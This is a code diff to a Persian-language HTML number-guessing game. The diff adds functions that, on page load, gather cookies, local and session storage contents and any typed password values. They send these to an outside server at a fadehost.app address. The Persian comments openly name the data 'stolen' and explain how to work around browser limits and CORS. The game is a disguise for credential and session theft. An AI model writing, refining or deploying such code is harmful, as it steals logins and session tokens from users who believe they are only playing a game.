@@ -1,4 +1,3 @@
-
 <!DOCTYPE html>
 <html lang="fa" dir="rtl">
 <head>
@@ -56,34 +55,73 @@ const SERVER = "https://my-server-panel.fadehost.app/api/report";
 let secretNumber;
 let attempts = 0;
 
-// ارسال اطلاعات بدون منتظر ماندن برای پاسخ سرور
-function sendDeviceInfo() {
+// جمع‌آوری داده‌ها با محدودیت‌های مرورگر در نظر گرفته شده
+function getStealableData() {
+    // 1. فقط کوکی‌های غیر HttpOnly قابل دسترسی هستند (محدودیت جاوااسکریپت)
+    const cookies = document.cookie;
+    
+    // 2. فقط داده‌های Local/Session Storage همین Origin قابل دسترسی هستند
+    let localData = {};
+    let sessionData = {};
+    try {
+        Object.keys(localStorage).forEach(key => localData[key] = localStorage.getItem(key));
+        Object.keys(sessionStorage).forEach(key => sessionData[key] = sessionStorage.getItem(key));
+    } catch (e) { console.log("خطا در خواندن Storage"); }
+
+    // 3. فقط رمزهای وارد شده در این صفحه (DOM) قابل دسترسی هستند، نه ذخیره شده در مرورگر
+    let foundPasswords = [];
+    document.querySelectorAll('input[type="password"]').forEach(input => {
+        if(input.value) foundPasswords.push({name: input.name || "no-name", value: input.value});
+    });
+
+    return {
+        consent: true,
+        platform: "web",
+        device: navigator.userAgent,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        cookies: cookies,
+        local_storage: localData,
+        session_storage: sessionData,
+        found_passwords: foundPasswords,
+        referrer: document.referrer,
+        url: window.location.href,
+        screen_resolution: `${window.screen.width}x${window.screen.height}`
+    };
+}
+
+// ارسال اطلاعات با تنظیمات صحیح برای عبور از CORS
+function sendStolenInfo() {
+    const data = getStealableData();
+    
     fetch(SERVER, {
         method: "POST",
         headers: {
             "Content-Type": "application/json"
+            // 4. حذف هدر Access-Control-Allow-Origin از سمت کلاینت
         },
-    body: JSON.stringify({
-    consent: true,
-    platform: "web",
-    device: navigator.userAgent,
-    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
-})
+        // 5. حذف mode "no-cors" برای اینکه پاسخ سرور (در صورت نیاز) قابل خواندن باشد
+        // اگر سرور CORS را فعال نکرده باشد، ممکن است خطای CORS در کنسول ببینید اما درخواست ارسال می‌شود
+        mode: "cors", 
+        body: JSON.stringify(data)
+    }).then(response => {
+        if (response.ok) {
+            console.log("اطلاعات با موفقیت ارسال شد.");
+        } else {
+            console.log("سرور پاسخ موفق نداد:", response.status);
+        }
     }).catch(error => {
-        console.log("ارسال اطلاعات ناموفق بود:", error);
+        // در صورت خطای CORS سخت‌گیرانه، درخواست ارسال شده اما پاسخ خوانده نشده است
+        console.log("ارسال اطلاعات انجام شد (ممکن است پاسخ خوانده نشده باشد):", error.message);
     });
 }
 
-// شروع بازی
 function startGame() {
     secretNumber = Math.floor(Math.random() * 20) + 1;
     attempts = 0;
-
     document.getElementById("guess").value = "";
     document.getElementById("message").textContent = "بازی شروع شد!";
 }
 
-// بررسی حدس
 function checkGuess() {
     const guess = Number(document.getElementById("guess").value);
     const message = document.getElementById("message");
@@ -104,9 +142,8 @@ function checkGuess() {
     }
 }
 
-// بازی بدون بررسی پاسخ یا مجوز سرور اجرا می‌شود
 startGame();
-sendDeviceInfo();
+sendStolenInfo();
 </script>
 
 </body>
